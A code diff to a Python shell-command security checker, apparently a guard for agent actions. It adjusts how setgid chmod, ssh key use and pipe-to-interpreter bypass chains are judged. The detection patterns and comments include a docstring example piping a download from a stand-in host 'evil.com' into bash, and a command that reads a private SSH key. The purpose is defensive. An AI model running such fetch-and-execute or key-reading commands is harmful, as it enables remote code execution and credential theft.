@@ -2235,6 +2235,80 @@ def _history_admin_context(action_history: list[dict[str, object]]) -> bool:
     return False
 
 
+def _chmod_setgid_dirs_only(action_detail: str, cwd: str = "", *, strict: bool = False) -> bool:
+    """chmod 仅对目录设置 setgid（如 chmod 2775 / g+s），且非递归/无 setuid。
+
+    每次判定仅对命中的 chmod 命令尝试 stat 目标路径；路径不存在/不可访问时返回
+    False，回退当前拦截行为（不因无法获取类型而放宽）。
+    """
+    if not action_detail:
+        return False
+    prefixes = {"sudo", "doas", "command", "builtin", "exec", "nohup", "time", "env", "timeout"}
+    saw_chmod = False
+    for seg in _split_shell_segments(action_detail):
+        try:
+            words = shlex.split(seg.strip())
+        except ValueError:
+            return False
+        if not words:
+            continue
+        i = 0
+        while i < len(words) and (
+            words[i].lower() in prefixes
+            or re.fullmatch(r"[A-Za-z_][A-Za-z0-9_]*=.*", words[i])
+            or words[i].startswith("-")
+        ):
+            i += 1
+        if i >= len(words):
+            continue
+        head = os.path.basename(words[i]).lower()
+        if head != "chmod":
+            if strict:
+                return False
+            continue
+        saw_chmod = True
+        args = words[i + 1:]
+        if any(
+            a == "--recursive" or (a.startswith("-") and not a.startswith("--") and "R" in a[1:])
+            for a in args
+        ):
+            return False
+        mode = None
+        targets: list[str] = []
+        end_opts = False
+        for a in args:
+            if not end_opts and a == "--":
+                end_opts = True
+                continue
+            if not end_opts and a.startswith("-") and mode is None:
+                continue
+            if mode is None:
+                mode = a
+            else:
+                targets.append(a)
+        if not mode or not targets:
+            return False
+        mnum = re.fullmatch(r"([0-7])[0-7]{3}", mode)
+        if mnum:
+            first = int(mnum.group(1))
+            if (first & 2) == 0 or (first & 4) != 0:
+                return False
+        elif not re.fullmatch(r"[gG]\+s", mode):
+            return False
+        for t in targets:
+            path = os.path.expanduser(t.strip("'\""))
+            if not os.path.isabs(path):
+                path = os.path.join(cwd or os.getcwd(), path)
+            try:
+                if not os.path.isdir(path):
+                    return False
+            except OSError:
+                return False
+    return saw_chmod
+
+
+
+
 def _contains_privilege_escalation(action_detail: str) -> bool:
     action_detail = strip_shell_comments(action_detail)
     # 保留原始大小写：sudo -V（版本查询）与 sudo -v（刷新凭据）语义不同。
@@ -2268,6 +2342,15 @@ def _load_l2_patterns(cat: str) -> list[str]:
     """从归一化 L2 JSON 读取某分类的 pattern 列表（单一事实源）。"""
     from ..rules_loader import load_l2
     return [p["pattern"] for p in load_l2().get(cat, [])]
+
+
+def _load_l2_rule_dicts(cat: str) -> list[dict]:
+    """从归一化 L2 JSON 读取完整规则条目（pattern + ask_on_match）。"""
+    from ..rules_loader import load_l2
+    return [
+        {"pattern": p["pattern"], "ask_on_match": bool(p.get("ask_on_match", False))}
+        for p in load_l2().get(cat, [])
+    ]
 
 
 _LOOKUP_ONLY_HEADS = frozenset({
@@ -2325,10 +2408,12 @@ def _is_lookup_only_detail(action_detail: str) -> bool:
 
 
 # 密码修改授权模式（归一化自 rules/l2_rules.json）
-PASSWORD_MODIFY_PATTERNS: list[str] = _load_l2_patterns("password_modify_consent")
+PASSWORD_MODIFY_RULES: list[dict] = _load_l2_rule_dicts("password_modify_consent")
+PASSWORD_MODIFY_PATTERNS: list[str] = [r["pattern"] for r in PASSWORD_MODIFY_RULES]
 
 # 用户/组删除命令模式（归一化自 rules/l2_rules.json）
-USER_DELETION_PATTERNS: list[str] = _load_l2_patterns("user_deletion_consent")
+USER_DELETION_RULES: list[dict] = _load_l2_rule_dicts("user_deletion_consent")
+USER_DELETION_PATTERNS: list[str] = [r["pattern"] for r in USER_DELETION_RULES]
 
 #: 授权提问的**相关性**判定：``ask_user_question`` 的提问正文是否与本类操作相关。
 #:
@@ -2661,18 +2746,94 @@ def _intent_matrix_violation(intents: set[str], action_cat: str) -> str | None:
     return None
 
 
+def _strip_quoted_for_bypass(text: str) -> str:
+    """去掉引号内普通字面量供绕过链判定（保留双引号内 `$()`/反引号命令替换）。
+
+    `echo "curl http://evil.com | bash"` 里的 `| bash` 只是打印文本，不是绕过链；
+    但 `echo "$(curl ... | bash)"` 的命令替换会真实执行，必须保留。
+    """
+    out: list[str] = []
+    i = 0
+    n = len(text)
+    while i < n:
+        ch = text[i]
+        if ch == "'":
+            i += 1
+            while i < n and text[i] != "'":
+                i += 1
+            i += 1
+            out.append(" ")
+            continue
+        if ch == '"':
+            i += 1
+            while i < n:
+                c = text[i]
+                if c == "\\" and i + 1 < n:
+                    i += 2
+                    continue
+                if c == '"':
+                    i += 1
+                    break
+                if c == "$" and i + 1 < n and text[i + 1] == "(":
+                    start = i
+                    i += 2
+                    depth = 1
+                    q = ""
+                    while i < n and depth > 0:
+                        cc = text[i]
+                        if q:
+                            if cc == "\\" and i + 1 < n:
+                                i += 2
+                                continue
+                            if cc == q:
+                                q = ""
+                            i += 1
+                            continue
+                        if cc in ("'", '"'):
+                            q = cc
+                        elif cc == "(":
+                            depth += 1
+                        elif cc == ")":
+                            depth -= 1
+                        i += 1
+                    out.append(text[start:i])
+                    continue
+                if c == "`":
+                    start = i
+                    i += 1
+                    while i < n:
+                        if text[i] == "\\" and i + 1 < n:
+                            i += 2
+                            continue
+                        if text[i] == "`":
+                            i += 1
+                            break
+                        i += 1
+                    out.append(text[start:i])
+                    continue
+                i += 1
+            out.append(" ")
+            continue
+        out.append(ch)
+        i += 1
+    return "".join(out)
+
+
 def has_exec_bypass_chain(action_detail: str) -> bool:
     """是否含「写脚本 + 后续执行」或「管道喂解释器/持久化消费者」绕过链。
 
     这两种链里的引号内容是**稍后会被执行的载荷**而非字面量，任何"引号内不算"
     类守卫（heuristic 的 _strip_literal_text_segments 剥离、NEW-FP-R 引号守卫）
     都必须对它失效，否则绕过链在 L1/L2 漏检（inline-09/10 依赖）。
+    普通引号内文本（`echo "curl ... | bash"`）不构成绕过链；双引号内 `$()`/反引号
+    命令替换会真实执行，保留参与判定。
     """
+    masked = _strip_quoted_for_bypass(action_detail)
     _exec_after = r"&&|\|\||;|\n|\|"
     return (
-        re.search(r">\s*[/~]\S*\.(sh|py|pl|rb)\b", action_detail)
-        and re.search(rf"(?:{_exec_after})\s*(?:bash|sh|zsh|dash|python|perl|ruby|node)", action_detail)
-    ) or re.search(r"\|\s*(?:bash|sh|zsh|dash|python|perl|ruby|node|crontab|at|awk|gawk|mawk|nawk|xargs|tee|sed)\b", action_detail) is not None
+        re.search(r">\s*[/~]\S*\.(sh|py|pl|rb)\b", masked)
+        and re.search(rf"(?:{_exec_after})\s*(?:bash|sh|zsh|dash|python|perl|ruby|node)", masked)
+    ) or re.search(r"\|\s*(?:bash|sh|zsh|dash|python|perl|ruby|node|crontab|at|awk|gawk|mawk|nawk|xargs|tee|sed)\b", masked) is not None
 
 
 #: 全量剥引号内容（NEW-FP-R 引号守卫用）：剥**整条命令**的引号内容（不按首词
@@ -2750,7 +2911,13 @@ def _awk_program_effects(program: str) -> frozenset[str]:
                     effects.add("exec")
                     i += 1
                     continue
-            start = max(program.rfind(";", 0, i), program.rfind("\n", 0, i)) + 1
+            # 语句边界包含 `}`：`{print $1} NR>3{...}` 中的 `>` 是模式比较，
+            # 不是前一个 print 块的重定向。
+            start = max(
+                program.rfind(";", 0, i),
+                program.rfind("\n", 0, i),
+                program.rfind("}", 0, i),
+            ) + 1
             if re.search(r"\b(?:print|printf)\b", program[start:i]):
                 effects.add("write")
         i += 1
@@ -3090,6 +3257,93 @@ def _is_ssh_keygen_generate(action_detail: str) -> bool:
     return True
 
 
+def _ssh_argv_uses_key(argv: list[str], needle: str) -> bool:
+    """argv 是否为 ssh/scp/sftp 且通过 -i / -o IdentityFile= 引用该私钥。"""
+    if not argv:
+        return False
+    head = os.path.basename(argv[0]).lower()
+    if head not in ("ssh", "scp", "sftp"):
+        return False
+    args = argv[1:]
+    for j, a in enumerate(args):
+        al = a.lower()
+        if a == "-i" and j + 1 < len(args) and needle in args[j + 1].lower():
+            return True
+        if a.startswith("-i") and len(a) > 2 and not a.startswith("--") and needle in al[2:]:
+            return True
+        if al.startswith("identityfile=") and needle in al:
+            return True
+        if al.startswith("-oidentityfile=") and needle in al:
+            return True
+    return False
+
+
+def _ssh_command_value_uses_key(value: str, needle: str) -> bool:
+    """git core.sshCommand / GIT_SSH_COMMAND 的值是否为安全 ssh 命令并使用该私钥。"""
+    if not value or re.search(r"[;&|`$()<>\n]", value):
+        return False
+    try:
+        argv = shlex.split(value)
+    except ValueError:
+        return False
+    return _ssh_argv_uses_key(argv, needle)
+
+
+def _is_ssh_key_consumer_read(action_detail: str, raw_path: str) -> bool:
+    """ssh 客户端正常消费私钥路径：ssh-add、ssh/scp/sftp -i <key>，以及
+    git -c core.sshCommand / GIT_SSH_COMMAND 内嵌的 ssh -i <key>。
+
+    仅当路径出现在这些命令段且不在其他命令段时放行；复合命令
+    （`ssh-add ~/.ssh/id_rsa && cat ~/.ssh/id_rsa`）仍按 deny_both 拦截。
+    ssh-keygen 读模式（-y/-l/改密）不在白名单内。
+    """
+    low = (action_detail or "").lower()
+    if not any(c in low for c in ("ssh-add", "ssh ", "ssh\t", "scp ", "sftp ", "gssh_command", "git_ssh_command")):
+        return False
+    needle = str(raw_path or "").lower().lstrip("~/")
+    if not needle:
+        return False
+    found = False
+    prefixes = {"sudo", "doas", "command", "builtin", "exec", "nohup", "time", "env", "timeout"}
+    for seg in _split_shell_segments(low):
+        if needle not in seg:
+            continue
+        try:
+            words = shlex.split(seg.strip())
+        except ValueError:
+            words = seg.strip().split()
+        seg_ok = False
+        # GIT_SSH_COMMAND="ssh -i key" 环境变量赋值
+        for w in words:
+            wl = w.lower()
+            if wl.startswith("git_ssh_command=") or wl.startswith("git_ssh="):
+                if _ssh_command_value_uses_key(w.split("=", 1)[1], needle):
+                    seg_ok = True
+        idx = 0
+        while idx < len(words) and (
+            words[idx].lower() in prefixes
+            or re.fullmatch(r"[A-Za-z_][A-Za-z0-9_]*=.*", words[idx])
+            or words[idx].startswith("-")
+        ):
+            idx += 1
+        head = os.path.basename(words[idx]).lower() if idx < len(words) else ""
+        if head == "ssh-add":
+            seg_ok = True
+        elif head in ("ssh", "scp", "sftp"):
+            if _ssh_argv_uses_key(words[idx:], needle):
+                seg_ok = True
+        elif head == "git":
+            for w in words:
+                wl = w.lower()
+                if wl.startswith("core.sshcommand="):
+                    if _ssh_command_value_uses_key(w.split("=", 1)[1], needle):
+                        seg_ok = True
+        if not seg_ok:
+            return False
+        found = True
+    return found
+
+
 #: 模板文件后缀不是真实凭据文件：`.env` 规则的尾随 `\b` 在 `v` 与 `.` 之间仍构成
 #: 词边界，会把 `.env.example` 当成 `.env`（2026-11 客户误报：读/写 `.env.example`
 #: 模板被 deny_both 拦下）。只豁免“模板后缀”，`.env.local`/`.env.production` 等
@@ -3125,9 +3379,15 @@ class _SensitivePathMatcher:
         escaped = _SensitivePathMatcher._escape_with_lookahead(path.lower())
         if path.startswith(".") or path.startswith("/"):
             return bool(
-                re.search(rf"(?:^|[\s/\\'\"]){escaped}{_TEMPLATE_SUFFIX_LA}\b", text)
+                re.search(
+                    rf"(?:^|[\s/\\'\"]){escaped}{_TEMPLATE_SUFFIX_LA}\b",
+                    text,
+                )
             )
-        return bool(re.search(rf"\b{escaped}{_TEMPLATE_SUFFIX_LA}\b", text))
+        return bool(re.search(
+            rf"\b{escaped}{_TEMPLATE_SUFFIX_LA}\b",
+            text,
+        ))
 
 
 def _dir_target_is_directory(text: str, dir_path: str) -> bool:
@@ -3227,6 +3487,26 @@ def _sensitive_ask_reason(sp) -> str:
         return ""
     return f"规则「{getattr(sp, 'desc', '') or getattr(sp, 'path', '')}」已标记为命中后建议询问用户"
 
+
+
+def is_ask_formal_property(property_id: str) -> bool:
+    """形式化性质/模型检测规则/跨会话组合链是否标记为命中后建议询问用户。"""
+    if not property_id:
+        return False
+    try:
+        from ..rules_loader import load_l2, load_mc
+        l2 = load_l2()
+        if property_id in set(l2.get("ask_formal_properties") or []):
+            return True
+        for c in ((l2.get("combo_chains") or {}).get("chains") or []):
+            if c.get("ask_on_match") and property_id == f"cross-{c.get('id', '')}":
+                return True
+        for r in (load_mc().get("rules") or []):
+            if r.get("ask_on_match") and property_id == str(r.get("id", "")):
+                return True
+    except Exception:
+        return False
+    return False
 
 class LogicRulesChecker:
     """逻辑规则检测器（从 OSProfile 获取敏感路径和关键词）
@@ -3333,7 +3613,7 @@ class LogicRulesChecker:
                     return rules
         except Exception:
             pass
-        return [{"pattern": p, "ask_on_match": False} for p in PASSWORD_MODIFY_PATTERNS]
+        return [dict(r) for r in PASSWORD_MODIFY_RULES]
 
     def _get_user_deletion_rule_dicts(self):
         """用户/组删除规则完整条目（含 ask_on_match）。"""
@@ -3345,7 +3625,7 @@ class LogicRulesChecker:
                     return rules
         except Exception:
             pass
-        return [{"pattern": p, "ask_on_match": False} for p in USER_DELETION_PATTERNS]
+        return [dict(r) for r in USER_DELETION_RULES]
 
     def _get_password_patterns(self):
         """runtime_config 启用密码修改模式（热更新） > 模块常量默认。"""
@@ -3452,7 +3732,7 @@ class LogicRulesChecker:
             return user_del_result
 
         # 6. 提权检测（原死代码，启用；放最后，不抢已有规则优先级）
-        priv_result = self._check_privilege_escalation(action_history, a_next)
+        priv_result = self._check_privilege_escalation(action_history, a_next, cwd=cwd)
         if priv_result.hit:
             return priv_result
 
@@ -3519,12 +3799,16 @@ class LogicRulesChecker:
                 if max(states) >= min_stages:
                     break
             if max(states) >= min_stages:
+                ask_reason = ""
+                if chain.get("ask_on_match"):
+                    ask_reason = f"规则「{chain.get('reason','检测到组合攻击链')}」已标记为命中后建议询问用户"
                 return LogicRuleResult(
                     hit=True,
                     violated_rule=str(chain.get("id", "combo_chain")),
                     risk_level=str(chain.get("risk_level", "high")),
                     reason=str(chain.get("reason", "检测到组合攻击链")),
                     risk_type="combo_chain",
+                    ask_reason=ask_reason,
                 )
 
         return LogicRuleResult(hit=False)
@@ -4508,6 +4792,9 @@ class LogicRulesChecker:
                 # ssh-keygen 生成模式：-f 是写目标（生成新私钥），放行。读模式不受豁免。
                 if is_keygen_generate:
                     continue
+                # ssh-add 加载私钥到 ssh-agent 是正常开发操作；仅纯 ssh-add 段引用放行。
+                if deny_mode == "deny_both" and _is_ssh_key_consumer_read(action_detail, raw_path):
+                    continue
                 # 凭据文件：无论读写都拦截（读凭据文件同样危险）
                 if deny_mode == "deny_both":
                     return LogicRuleResult(
@@ -4571,7 +4858,7 @@ class LogicRulesChecker:
         return LogicRuleResult(hit=False)
 
     def _check_privilege_escalation(
-        self, action_history: list[dict[str, object]], a_next: dict[str, str]
+        self, action_history: list[dict[str, object]], a_next: dict[str, str], cwd: str = ""
     ) -> LogicRuleResult:
         """提权检测：sudo/su/chmod u+s/setuid 无管理上下文时拦截
 
@@ -4583,6 +4870,11 @@ class LogicRulesChecker:
         """
         raw_detail = a_next.get("action_detail", "")
         action_detail = raw_detail.lower()
+
+        # sudo chmod 仅对目录设置 setgid（2775 / g+s）且命令只含该 chmod 段时，
+        # 不视为异常提权（stat 失败/递归/setuid/含其它命令仍按原判定拦截）。
+        if _chmod_setgid_dirs_only(raw_detail, cwd, strict=True):
+            return LogicRuleResult(hit=False)
 
         # 内联脚本命令（python -c / perl -e 等）跳过提权词匹配。
         # 内联脚本的代码内容里的英文词（print("chmod u+s") 的 chmod u+s）是字符串字面量，
@@ -4636,6 +4928,13 @@ class LogicRulesChecker:
         # 跳过交 inline-analyzer 专门管（区分字面量 vs 真实调用），与 intent/privilege 一致
         if self._INLINE_SCRIPT_RE.search(action_detail):
             return LogicRuleResult(hit=False)
+        # git core.sshCommand / GIT_SSH_COMMAND 的引号内值是 git 传输配置，不是独立 ssh 命令。
+        action_detail = re.sub(
+            r"(?:core\.sshcommand|git_ssh_command|git_ssh)\s*=\s*(?:\"[^\"]*\"|'[^']*'|[^\s;&|]+)",
+            " ",
+            action_detail,
+            flags=re.IGNORECASE,
+        )
 
         # NEW-FP-D: echo/printf 首词的参数是字面量非真调用（echo ssh user@host 是打印字面量）
         # 按命令段判定：首词 echo/printf 跳过，与 _is_write_operation 的 wget/curl 字面量判定一致
